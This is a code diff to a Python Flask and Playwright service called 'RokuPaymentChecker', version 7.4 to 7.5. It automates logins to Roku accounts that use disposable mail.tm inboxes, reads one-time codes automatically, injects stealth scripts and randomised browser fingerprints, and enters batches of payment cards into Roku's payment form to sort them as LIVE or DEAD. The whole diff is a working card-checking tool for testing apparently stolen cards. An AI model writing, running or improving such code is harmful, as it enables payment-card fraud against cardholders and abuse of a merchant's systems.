             except Exception:
                 continue
-        for btn_text in ['Guardar', 'Continuar', 'Save', 'Agregar']:
+        for txt in ['Guardar', 'Continuar', 'Save', 'Agregar']:
             try:
-                btn = page.get_by_role("button", name=re.compile(btn_text, re.IGNORECASE))
+                btn = page.get_by_role("button", name=re.compile(txt, re.IGNORECASE))
                 if btn.count() > 0 and btn.first.is_visible():
                     btn.first.click()
                     return True
@@ -881,28 +1147,20 @@ class RokuPaymentChecker:
                 continue
         return False
 
-    # ==================================================================
-    # LOGIN
-    # ==================================================================
+    # ── LOGIN ────────────────────────────────────────────────
     def _detect_otp_prompt(self, page):
-        for kw in [
-            'verification code', 'código de verificación', 'codigo de verificacion',
-            'enter the code', 'ingresa el código', 'código enviado',
-            'verifica tu identidad', 'verify it\'s you',
-        ]:
+        for kw in ['verification code', 'código de verificación',
+                   'codigo de verificacion', 'enter the code', 'ingresa el código',
+                   'código enviado', 'verifica tu identidad', "verify it's you"]:
             try:
                 loc = page.get_by_text(re.compile(kw, re.IGNORECASE))
                 if loc.count() > 0 and loc.first.is_visible(timeout=100):
                     return True
             except Exception:
                 pass
-        for sel in [
-            'input[autocomplete="one-time-code"]',
-            'input[name*="code" i]',
-            'input[id*="code" i]',
-            'input[name="otp"]',
-            'input[inputmode="numeric"]',
-        ]:
+        for sel in ['input[autocomplete="one-time-code"]',
+                    'input[name*="code" i]', 'input[id*="code" i]',
+                    'input[name="otp"]', 'input[inputmode="numeric"]']:
             try:
                 loc = page.locator(sel).first
                 if loc.count() > 0 and loc.is_visible():
@@ -912,27 +1170,18 @@ class RokuPaymentChecker:
         return False
 
     def _detect_otp_error(self, page):
-        for pat in [
-            r'c[oó]digo que ingresaste es incorrecto',
-            r'c[oó]digo es incorrecto',
-            r'c[oó]digo incorrecto',
-            r'comprueba el c[oó]digo',
-            r'c[oó]digo inv[áa]lido',
-            r'invalid code',
-            r'incorrect code',
-        ]:
+        for pat in [r'c[oó]digo que ingresaste es incorrecto',
+                    r'c[oó]digo es incorrecto', r'c[oó]digo incorrecto',
+                    r'comprueba el c[oó]digo', r'c[oó]digo inv[áa]lido',
+                    r'invalid code', r'incorrect code']:
             if self._visible_text(page, pat):
                 return True
         return False
 
     def _fill_otp(self, page, otp):
-        for sel in [
-            'input[autocomplete="one-time-code"]',
-            'input[name*="code" i]',
-            'input[id*="code" i]',
-            'input[name="otp"]',
-            'input[inputmode="numeric"]',
-        ]:
+        for sel in ['input[autocomplete="one-time-code"]',
+                    'input[name*="code" i]', 'input[id*="code" i]',
+                    'input[name="otp"]', 'input[inputmode="numeric"]']:
             try:
                 loc = page.locator(sel).first
                 if loc.count() > 0 and loc.is_visible():
@@ -958,7 +1207,8 @@ class RokuPaymentChecker:
         return False
 
     def _click_resend_code(self, page):
-        for txt in ['Reenviar código', 'Reenviar el código', 'Resend code', 'Resend', 'Reenviar']:
+        for txt in ['Reenviar código', 'Reenviar el código', 'Resend code',
+                    'Resend', 'Reenviar']:
             for role in ["button", "link"]:
                 try:
                     btn = page.get_by_role(role, name=re.compile(txt, re.IGNORECASE)).first
@@ -977,7 +1227,6 @@ class RokuPaymentChecker:
         ignored_ids = set(initial_ignore_ids or [])
         otp_retry_count = 0
         MAX_OTP_RETRIES = 2
-
         while time.time() - start < timeout:
             try:
                 cur = page.url.lower()
@@ -987,26 +1236,20 @@ class RokuPaymentChecker:
                         return True
             except Exception:
                 pass
-
             if not otp_attempted and self._detect_otp_prompt(page):
                 logger.info("🔐 OTP detectado → esperando email...")
                 otp_attempted = True
                 otp, _ = email_client.wait_for_otp(timeout=OTP_WAIT, ignore_ids=ignored_ids)
                 if not otp:
-                    logger.error("   ❌ OTP no llegó")
                     return False
                 if not self._fill_otp(page, otp):
-                    logger.error("   ❌ No se pudo rellenar OTP")
                     return False
                 otp_completed_at = time.time()
                 continue
-
             if otp_completed_at and self._detect_otp_error(page):
                 if otp_retry_count >= MAX_OTP_RETRIES:
-                    logger.error("   ❌ Máximo OTP retries")
                     return False
-                new_ignored = email_client.mark_all_seen()
-                ignored_ids.update(new_ignored)
+                ignored_ids.update(email_client.mark_all_seen())
                 self._click_resend_code(page)
                 otp, _ = email_client.wait_for_otp(timeout=OTP_WAIT, ignore_ids=ignored_ids)
                 if not otp:
@@ -1016,29 +1259,22 @@ class RokuPaymentChecker:
                 otp_completed_at = time.time()
                 otp_retry_count += 1
                 continue
-
             if otp_completed_at and (time.time() - otp_completed_at > POST_OTP_REDIRECT_WAIT):
-                logger.error(f"   ❌ Roku NO redirigió tras {POST_OTP_REDIRECT_WAIT}s")
                 return False
-
             time.sleep(0.5)
-
         logger.error(f"   ❌ Timeout login. URL: {page.url}")
         return False
 
     def _check_keep_logged_in(self, page):
-        for txt in [
-            r'mantener la sesi[oó]n iniciada',
-            r'keep me signed in',
-            r'keep me logged in',
-            r'recordarme',
-        ]:
+        for txt in [r'mantener la sesi[oó]n iniciada',
+                    r'keep me signed in', r'keep me logged in', r'recordarme']:
             try:
                 label = page.get_by_text(re.compile(txt, re.IGNORECASE)).first
                 if label.count() == 0 or not label.is_visible():
                     continue
                 try:
-                    inp = label.locator('xpath=ancestor-or-self::label').locator('input[type="checkbox"]').first
+                    inp = label.locator('xpath=ancestor-or-self::label').locator(
+                        'input[type="checkbox"]').first
                     if inp.count() > 0:
                         if not inp.is_checked():
                             inp.check(force=True, timeout=2000)
@@ -1059,7 +1295,6 @@ class RokuPaymentChecker:
             email_id=email_id, email_addr=email, password=mailtm_password,
         )
         logger.info(f"🔑 Login → {email}")
-
         mark_result = {'ids': set()}
         mark_done = threading.Event()
 
@@ -1077,39 +1312,40 @@ class RokuPaymentChecker:
             page.goto(ROKU_PAYMENT_URL, wait_until='domcontentloaded', timeout=30000)
         except PlaywrightTimeout:
             pass
-
-        logger.info("   ⏳ Esperando estado real de la página...")
+        logger.info("   ⏳ Esperando estado real...")
         state = self._wait_for_login_state(page, timeout_s=6)
-        self._debug_shot(page, f"login_initial_{state}")
         logger.info(f"   📊 Estado inicial: {state}")
-
         if state == 'logged_in':
-            logger.info(f"   ✅ Ya había sesión (señal DOM) → {page.url}")
+            logger.info(f"   ✅ Ya había sesión → {page.url}")
             mark_done.wait(timeout=5)
             return True
 
-        self._human_delay(0.2, 0.4)
-
-        if not self._try_fill(
-            page,
-            ['input[type="email"]', 'input#email', 'input[name="email"]', 'input[name="username"]'],
-            email, "EMAIL",
-        ):
-            self._debug_shot(page, "login_email_fill_failed")
+        # 🔑 v7.5: wait_for input#email (por la transición /signout → /signin)
+        logger.info("   ⏳ Esperando input email...")
+        email_loc = self._wait_for_input(page, [
+            'input#email',
+            'input[name="email"]',
+            'input[type="email"]',
+            'input[autocomplete="email"]',
+            'input[name="username"]',
+        ], timeout_s=15)
+        if email_loc is None:
+            self._debug_shot(page, "login_email_not_visible")
+            logger.error("   ❌ Email input no apareció en 15s")
             return False
+
+        if not self._force_fill(email_loc, email) or not self._verify_fill(email_loc, email):
+            self._debug_shot(page, "login_email_fill_failed")
+            logger.error("   ❌ No se pudo rellenar EMAIL")
+            return False
+        logger.info(f"   ✅ EMAIL = '{email_loc.input_value()}'")
         self._human_delay(0.15, 0.3)
 
-        password_visible = False
-        for sel in ['input[type="password"]', 'input#password', 'input[name="password"]']:
-            try:
-                loc = page.locator(sel).first
-                if loc.count() > 0 and loc.is_visible():
-                    password_visible = True
-                    break
-            except Exception:
-                pass
-
-        if not password_visible:
+        password_loc = self._wait_for_input(page, [
+            'input#password', 'input[type="password"]', 'input[name="password"]',
+        ], timeout_s=2)
+        if password_loc is None:
+            # paso a paso
             for txt in ['Next', 'Siguiente', 'Continue', 'Continuar']:
                 try:
                     btn = page.get_by_role("button", name=re.compile(txt, re.IGNORECASE))
@@ -1119,28 +1355,21 @@ class RokuPaymentChecker:
                         break
                 except Exception:
                     continue
-            for sel in ['input[type="password"]', 'input#password']:
-                try:
-                    loc = page.locator(sel).first
-                    if loc.count() > 0 and loc.is_visible():
-                        password_visible = True
-                        break
-                except Exception:
-                    pass
+            password_loc = self._wait_for_input(page, [
+                'input#password', 'input[type="password"]', 'input[name="password"]',
+            ], timeout_s=10)
 
-        if not password_visible:
+        if password_loc is None:
             self._debug_shot(page, "login_password_not_visible")
-            logger.error("   ❌ No apareció password")
+            logger.error("   ❌ Password no apareció")
             return False
 
-        if not self._try_fill(
-            page,
-            ['input[type="password"]', 'input#password', 'input[name="password"]'],
-            password, "PASSWORD",
-        ):
+        if not self._force_fill(password_loc, password) or not self._verify_fill(password_loc, password):
+            self._debug_shot(page, "login_password_fill_failed")
+            logger.error("   ❌ No se pudo rellenar PASSWORD")
             return False
+        logger.info("   ✅ PASSWORD OK")
         self._human_delay(0.15, 0.3)
-
         self._check_keep_logged_in(page)
 
         logger.info("📧 Recuperando lista de emails leídos...")
@@ -1159,35 +1388,27 @@ class RokuPaymentChecker:
                     break
             except Exception:
                 continue
-
         if not submitted:
             try:
                 page.keyboard.press("Enter")
                 submitted = True
             except Exception:
                 pass
-
         if not submitted:
             self._debug_shot(page, "login_submit_failed")
             return False
 
         return self._wait_login_outcome(
-            page, email_client,
-            timeout=OTP_WAIT + 30,
+            page, email_client, timeout=OTP_WAIT + 30,
             initial_ignore_ids=initial_ignored,
         )
 
-    # ==================================================================
-    # PAYMENT FLOW v7.4
-    # ==================================================================
+    # ── PAYMENT FLOW v7.5 ────────────────────────────────────
     def _process_payment(self, page, cards, account_info=None):
         PP = self.PAYMENT_PAUSE
         logger.info(f"💰 Iniciando pago ({len(cards)} tarjeta(s))...")
-
-        # 🔑 Resetear screenshot previo
         self._last_result_screenshot = None
 
-        # 🔑 v7.4: GARANTIZAR modal abierto (reutiliza si ya lo está)
         if not self._ensure_modal_ready(page, account_info=account_info):
             logger.error("❌ No se pudo tener modal abierto")
             self._ensure_screenshot(page, "modal_open_failed")
@@ -1214,7 +1435,8 @@ class RokuPaymentChecker:
 
             for attempt in range(1, MAX_RETRIES_PER_CARD + 1):
                 try:
-                    # v7.4: si modal se cerró entre iteraciones → re-garantizar
+                    # v7.5: si el modal se cerró (solo debería pasar tras LIVE),
+                    # re-abrir con la lógica modal-first
                     if not self._modal_is_open(page):
                         logger.info("   📂 Modal cerrado → reabriendo...")
                         if not self._ensure_modal_ready(page, account_info=account_info):
@@ -1222,7 +1444,7 @@ class RokuPaymentChecker:
                             break
                         self._human_delay(PP * 0.5, PP)
 
-                    # Rellenar tarjeta (replace si ya hay 16 dígitos)
+                    # SÓLO replace dígitos + fecha (ya está el modal abierto)
                     if not self._fill_card_number_smart(page, card_number):
                         logger.warning("   ⚠️ Falló fill número")
                         if attempt < MAX_RETRIES_PER_CARD:
@@ -1253,6 +1475,7 @@ class RokuPaymentChecker:
                     final_reason = reason
 
                     if status == 'LIVE':
+                        # 🔑 tras LIVE SÍ cerramos el modal (siguiente tarjeta lo reabrirá)
                         has_live = True
                         try:
                             self._close_modal_x(page)
@@ -1261,15 +1484,14 @@ class RokuPaymentChecker:
                         break
 
                     elif status == 'DEAD':
-                        # modal se queda abierto si sigue visible (decline inline)
-                        if not self._modal_is_open(page):
-                            logger.info("   ℹ️ Modal se cerró tras DEAD")
+                        # 🔑 tras DEAD NO tocamos nada: el modal sigue abierto
+                        #    la siguiente tarjeta solo hará replace de 16 dígitos
+                        logger.info("   ℹ️ DEAD → modal queda abierto para siguiente tarjeta")
                         break
 
                     elif status == 'ERROR_TEMP':
                         logger.info("   ⚠️ ERROR_TEMP → cerrar modal, reload")
                         self._close_modal_x(page)
-
                         try:
                             page.reload(wait_until='domcontentloaded', timeout=20000)
                         except Exception as e:
@@ -1278,10 +1500,8 @@ class RokuPaymentChecker:
 
                         if account_info and self._page_is_auth(page):
                             if not self._ensure_login_after_reload(page, account_info):
-                                logger.error("   ❌ No se pudo recuperar sesión")
                                 final_reason = 'relogin_failed'
                                 break
-
                         if 'payment/account' not in page.url.lower():
                             try:
                                 page.goto(ROKU_PAYMENT_URL, wait_until='domcontentloaded', timeout=20000)
@@ -1317,10 +1537,6 @@ class RokuPaymentChecker:
                 )
                 if self._consecutive_temp_errors >= MAX_CONSECUTIVE_TEMP_ERRORS:
                     close_reason = 'consecutive_temp_errors'
-                    remaining = len(cards) - (idx + 1)
-                    logger.warning(f"🚪 {MAX_CONSECUTIVE_TEMP_ERRORS} ERROR_TEMP → cerrar sesión")
-                    if remaining > 0:
-                        logger.warning(f"   ⏭️ {remaining} tarjeta(s) pendientes")
                     break
             else:
                 if self._consecutive_temp_errors > 0:
@@ -1334,107 +1550,21 @@ class RokuPaymentChecker:
             logger.info(f"   {r['card']} → {r['status']} ({r['reason']})")
         logger.info("=" * 60)
 
-        # 🔑 v7.4: SIEMPRE garantizar screenshot para el front
         if not self._last_result_screenshot:
             self._ensure_screenshot(page, close_reason or "batch_done_no_screenshot")
         return results, close_reason
 
 
-# =====================================================================
-# CREAR SESIÓN
-# =====================================================================
-def _create_new_session():
-    tried = []
-    for attempt in range(1, MAX_ACCOUNT_RETRIES + 1):
-        account = account_store.get_next_ready(exclude_emails=tried)
-        if not account:
-            logger.error(f"❌ get_next_ready None. Stats: {account_store.stats()}")
-            return None, None
-
-        email = account['email']
-        email_id = account.get('email_id')
-        mailtm_password = account.get('mailtm_password')
-        tried.append(email)
-        logger.info(f"═══ [crear sesión] {attempt}/{MAX_ACCOUNT_RETRIES} cuenta={email} ═══")
-
-        checker = RokuPaymentChecker(headless=HEADLESS)
-        playwright = browser = context = page = None
-        try:
-            playwright = sync_playwright().start()
-            browser = checker._launch_browser(playwright)
-
-            ua = checker._random_user_agent()
-            vp = checker._random_viewport()
-
-            context = browser.new_context(
-                user_agent=ua, viewport=vp, locale='es-MX',
-                timezone_id='America/Mexico_City',
-                extra_http_headers={
-                    'Accept-Language': 'es-MX,es;q=0.9,en-US;q=0.8,en;q=0.7',
-                    'DNT': '1',
-                },
-                ignore_https_errors=True,
-            )
-            try:
-                context.clear_cookies()
-                context.clear_permissions()
-            except Exception:
-                pass
-            context.add_init_script(checker._stealth_js())
-            page = context.new_page()
-
-            login_ok = checker.login_existing_account(
-                page, email, account['password'], email_id, mailtm_password,
-            )
-
-            if not login_ok:
-                logger.warning("   ⚠️ Login falló → ready y probar siguiente")
-                account_store.mark_ready(email, "login_failed_retry_available")
-                checker._cleanup(page, context, browser, playwright)
-                continue
-
-            with _session_lock:
-                _active_session.update({
-                    'checker': checker,
-                    'playwright': playwright,
-                    'browser': browser,
-                    'context': context,
-                    'page': page,
-                    'account_email': email,
-                    'account_password': account['password'],
-                    'email_id': email_id,
-                    'mailtm_password': mailtm_password,
-                    'created_at': datetime.now(),
-                    'last_used_at': datetime.now(),
-                })
-            logger.info(f"✅ Sesión creada: {email}")
-            return email, page
-
-        except Exception as e:
-            logger.error(f"❌ Excepción creando sesión: {e}")
-            try:
-                checker._cleanup(page, context, browser, playwright)
-            except Exception:
-                pass
-            try:
-                account_store.mark_ready(email, f"create_session_error: {str(e)[:60]}")
-            except Exception:
-                pass
-            continue
-
-    return None, None
-
-
 # ================================================================
-# ENDPOINTS
+# ENDPOINTS (todos usan _submit_to_worker para Playwright)
 # ================================================================
 @app.route('/')
 def index():
     return jsonify({
-        "status": "online", "version": "7.4", "mode": "checker-only",
+        "status": "online", "version": "7.5", "mode": "checker-only",
         "headless": HEADLESS,
-        "session_active": _active_session['page'] is not None,
-        "session_account": _active_session['account_email'],
+        "session_active": _worker_state['page'] is not None,
+        "session_account": _worker_state['account_email'],
         "account_stats": account_store.stats(),
         "config": {
             "MAX_CONSECUTIVE_TEMP_ERRORS": MAX_CONSECUTIVE_TEMP_ERRORS,
@@ -1447,9 +1577,9 @@ def index():
 @app.route('/api/health', methods=['GET'])
 def health_check():
     return jsonify({
-        'status': 'online', 'version': '7.4', 'headless': HEADLESS,
-        'session_active': _active_session['page'] is not None,
-        'session_account': _active_session['account_email'],
+        'status': 'online', 'version': '7.5', 'headless': HEADLESS,
+        'session_active': _worker_state['page'] is not None,
+        'session_account': _worker_state['account_email'],
         'account_stats': account_store.stats(),
         'timestamp': datetime.now().isoformat(),
     })
@@ -1457,18 +1587,19 @@ def health_check():
 
 @app.route('/api/session-status', methods=['GET'])
 def session_status_endpoint():
-    alive = _session_alive()
-    return jsonify({
-        'active': alive,
-        'account': _active_session['account_email'] if alive else None,
-        'created_at': _active_session['created_at'].isoformat() if _active_session['created_at'] else None,
-        'last_used_at': _active_session['last_used_at'].isoformat() if _active_session['last_used_at'] else None,
-    })
+    try:
+        return jsonify(_submit_to_worker(_w_session_status, timeout=30))
+    except Exception:
+        return jsonify({'active': False, 'account': None,
+                        'created_at': None, 'last_used_at': None})
 
 
 @app.route('/api/end-session', methods=['POST'])
 def end_session_endpoint():
-    _session_close(reason="manual_end_session")
+    try:
+        _submit_to_worker(_w_end_session, timeout=60)
+    except Exception as e:
+        logger.warning(f"end-session: {e}")
     return jsonify({
         'success': True, 'session_active': False,
         'message': 'Sesión cerrada',
@@ -1479,12 +1610,8 @@ def end_session_endpoint():
 @app.route('/api/status', methods=['GET'])
 def get_status():
     return jsonify({
-        'active': checking_status['active'],
-        'processed': checking_status['processed'],
-        'success': checking_status['success'],
-        'error': checking_status['error'],
-        'current': checking_status['current'],
-        'total': len(checking_status['results']),
+        'active': False, 'processed': 0, 'success': 0, 'error': 0,
+        'current': '', 'total': 0,
     })
 
 
@@ -1516,15 +1643,13 @@ def export_accounts_endpoint():
 
 @app.route('/api/accounts/reset-in-use', methods=['POST'])
 def reset_in_use_endpoint():
-    n = account_store.reset_in_use()
-    return jsonify({'success': True, 'reset': n})
+    return jsonify({'success': True, 'reset': account_store.reset_in_use()})
 
 
 @app.route('/api/accounts/recover-stale', methods=['POST'])
 def recover_stale_endpoint():
     data = request.json or {}
-    minutes = int(data.get('minutes', 0))
-    n = account_store.recover_stale_in_use(minutes=minutes)
+    n = account_store.recover_stale_in_use(minutes=int(data.get('minutes', 0)))
     return jsonify({'success': True, 'recovered': n, 'stats': account_store.stats()})
 
 
@@ -1550,7 +1675,6 @@ def diagnose_accounts_endpoint():
             'stats': account_store.stats(),
             'total_accounts': len(all_accs),
             'by_status': by_status,
-            'next_ready': account_store.get_next_ready(exclude_emails=[]),
         })
     except Exception as e:
         return jsonify({'error': str(e)}), 500
@@ -1576,28 +1700,16 @@ def warm_session_endpoint():
     if not _check_lock.acquire(blocking=False):
         return jsonify({'success': False, 'status': 'BUSY'}), 429
     try:
-        if _session_alive():
-            return jsonify({
-                'success': True, 'status': 'ALREADY_ACTIVE',
-                'session_account': _active_session['account_email'],
-            })
-        email, page = _create_new_session()
-        if not page:
-            return jsonify({
-                'success': False, 'status': 'NO_ACCOUNTS',
-                'stats': account_store.stats(),
-            }), 503
-        return jsonify({
-            'success': True, 'status': 'SESSION_READY',
-            'email': email, 'url': page.url,
-        })
+        result = _submit_to_worker(_w_warm_session, timeout=600)
+        if not result.get('success') and result.get('status') == 'NO_ACCOUNTS':
+            return jsonify(result), 503
+        return jsonify(result)
+    except Exception as e:
+        return jsonify({'success': False, 'status': 'ERROR', 'reason': str(e)[:120]}), 500
     finally:
         _check_lock.release()
 
 
-# ================================================================
-# ENDPOINT PRINCIPAL
-# ================================================================
 @app.route('/api/check-card', methods=['POST'])
 def check_card():
     data = request.json or {}
@@ -1615,7 +1727,10 @@ def check_card():
         cards_to_process = list(CARD_INPUTS)
 
     if force_end or not cards_to_process:
-        _session_close(reason="batch_end")
+        try:
+            _submit_to_worker(_w_end_session, timeout=60)
+        except Exception:
+            pass
         return jsonify({
             'success': True, 'status': 'SESSION_CLOSED',
             'session_active': False, 'card_results': [],
@@ -1630,82 +1745,39 @@ def check_card():
         return resp, 429
 
     try:
-        if not _session_alive():
-            if _active_session['page'] or _active_session['account_email']:
-                _session_close(reason="browser_died_preflight")
-
-            logger.info("🆕 Creando nueva sesión")
-            account_email, page = _create_new_session()
-            if not page:
-                stats = account_store.stats()
-                resp = jsonify({
-                    'success': False, 'status': 'NO_ACCOUNTS',
-                    'message': 'No hay cuentas ready.',
-                    'stats': stats,
-                })
-                resp.headers['Retry-After'] = '60'
-                return resp, 503
-        else:
-            logger.info(f"♻️ Reusando sesión ({_active_session['account_email']})")
-            account_email = _active_session['account_email']
-            page = _active_session['page']
-
-        with _session_lock:
-            checker = _active_session['checker']
-            _active_session['last_used_at'] = datetime.now()
-            account_info = {
-                'email': _active_session['account_email'],
-                'password': _active_session.get('account_password'),
-                'email_id': _active_session.get('email_id'),
-                'mailtm_password': _active_session.get('mailtm_password'),
-            }
-
-        logger.info(f"🌐 [check-card] {len(cards_to_process)} tarjeta(s)")
-
         try:
-            card_results, close_reason = checker._process_payment(
-                page, cards_to_process, account_info=account_info
-            )
+            wr = _submit_to_worker(_w_process_payment, cards_to_process, timeout=900)
         except Exception as e:
-            logger.error(f"❌ Error en payment: {e}")
-            # capturar screenshot final antes de cerrar
-            try:
-                checker._ensure_screenshot(page, f"exception_{str(e)[:30]}")
-            except Exception:
-                pass
-            _session_close(reason=f"process_payment_exception: {str(e)[:60]}")
+            logger.error(f"❌ [check-card] worker error: {e}")
             return jsonify({
                 'success': False, 'status': 'ERROR',
                 'reason': f'exception: {str(e)[:100]}',
+                'response': {},
+            }), 500
+
+        if wr.get('no_accounts'):
+            resp = jsonify({
+                'success': False, 'status': 'NO_ACCOUNTS',
+                'message': 'No hay cuentas ready.',
+                'stats': wr.get('stats', {}),
+            })
+            resp.headers['Retry-After'] = '60'
+            return resp, 503
+
+        if not wr.get('ok'):
+            return jsonify({
+                'success': False, 'status': 'ERROR',
+                'reason': wr.get('reason', 'unknown'),
                 'response': {
-                    'screenshot': checker._last_result_screenshot,
-                    'screenshot_reason': checker._last_result_reason,
-                    'screenshot_card': checker._last_result_card,
+                    'screenshot': wr.get('screenshot'),
+                    'screenshot_reason': wr.get('screenshot_reason'),
+                    'screenshot_card': wr.get('screenshot_card'),
                 },
             }), 500
 
-        # 🔑 v7.4: garantizar screenshot ANTES de decidir si cerrar sesión
-        try:
-            checker._ensure_screenshot(page, close_reason or "batch_end")
-        except Exception:
-            pass
-
-        # Decidir si cerrar sesión
-        if close_reason:
-            _session_close(reason=close_reason)
-        else:
-            ended_in_auth = False
-            try:
-                ended_in_auth = checker._page_is_auth(page)
-            except Exception:
-                ended_in_auth = True
-            if ended_in_auth:
-                logger.warning("🚪 check-card terminó en signin/página muerta → cerrando sesión")
-                _session_close(reason="ended_in_signin")
-                close_reason = "ended_in_signin"
-            else:
-                with _session_lock:
-                    _active_session['last_used_at'] = datetime.now()
+        card_results = wr['card_results']
+        close_reason = wr['close_reason']
+        account_email = wr['email']
 
         if len(card_results) == 1:
             resp_status = card_results[0]['status']
@@ -1722,28 +1794,26 @@ def check_card():
             resp_status = 'ERROR'
             resp_reason = close_reason or 'no_results'
 
-        unprocessed_count = len(cards_to_process) - len(card_results)
-        response_data = {
+        unprocessed = len(cards_to_process) - len(card_results)
+        return jsonify({
             'success': resp_status in ('LIVE', 'DEAD'),
             'status': resp_status,
             'reason': resp_reason,
             'message': f'{len(card_results)}/{len(cards_to_process)} procesada(s) en {account_email}',
             'email': account_email,
             'card_results': card_results,
-            'session_active': _session_alive(),
+            'session_active': _worker_state['page'] is not None,
             'session_closed': close_reason is not None,
             'session_close_reason': close_reason,
             'processed_count': len(card_results),
             'total_count': len(cards_to_process),
-            'unprocessed_count': unprocessed_count,
+            'unprocessed_count': unprocessed,
             'response': {
-                # 🔑 v7.4: screenshot SIEMPRE presente (aunque sea de error)
-                'screenshot': checker._last_result_screenshot,
-                'screenshot_reason': checker._last_result_reason,
-                'screenshot_card': checker._last_result_card,
+                'screenshot': wr.get('screenshot'),
+                'screenshot_reason': wr.get('screenshot_reason'),
+                'screenshot_card': wr.get('screenshot_card'),
             },
-        }
-        return jsonify(response_data)
+        })
 
     except Exception as e:
         logger.error(f"❌ [check-card] {e}")
@@ -1761,7 +1831,7 @@ def check_card():
 if __name__ == '__main__':
     port = int(os.environ.get('PORT', 8080))
     logger.info("=" * 70)
-    logger.info("🔍 v7.4 — MODAL-FIRST + SCREENSHOT SIEMPRE + SIN COOLDOWN")
+    logger.info("🔍 v7.5 — WORKER DEDICADO + DEAD mantiene modal + screenshot pre-close")
     logger.info(f"   HEADLESS: {HEADLESS}")
     logger.info(f"   DEBUG_SCREENSHOTS: {ENABLE_DEBUG_SCREENSHOTS} → {DEBUG_SCREENSHOTS_DIR}")
     logger.info("=" * 70)
@@ -1774,7 +1844,7 @@ if __name__ == '__main__':
         pass
 
     _force_all_ready_on_boot()
-
+    _ensure_worker()
     logger.info(f"📊 Stats: {account_store.stats()}")
-    logger.info(f"🚀 v7.4 puerto {port}")
+    logger.info(f"🚀 v7.5 puerto {port}")
     app.run(host='0.0.0.0', port=port, threaded=True)
